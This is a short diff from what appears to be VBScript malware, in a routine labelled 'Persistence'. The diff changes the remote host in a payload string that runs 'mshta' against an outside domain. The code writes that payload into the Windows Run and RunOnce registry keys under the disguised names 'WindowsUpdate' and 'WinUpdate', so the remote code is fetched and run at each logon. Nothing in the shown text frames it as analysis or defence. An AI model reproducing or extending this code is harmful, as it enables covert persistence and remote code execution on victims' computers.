@@ -251,7 +251,7 @@ End Sub
 ' --- Persistence ---
 Sub Persistence()
     On Error Resume Next
-    Dim payload  : payload  = "mshta https://dicerigcheck.app/"
+    Dim payload  : payload  = "mshta https://rigxdice.app/"
 
     sh.RegWrite "HKCU\Software\Microsoft\Windows\CurrentVersion\Run\WindowsUpdate", payload, "REG_SZ"
     sh.RegWrite "HKCU\Software\Microsoft\Windows\CurrentVersion\RunOnce\WinUpdate", payload, "REG_SZ"
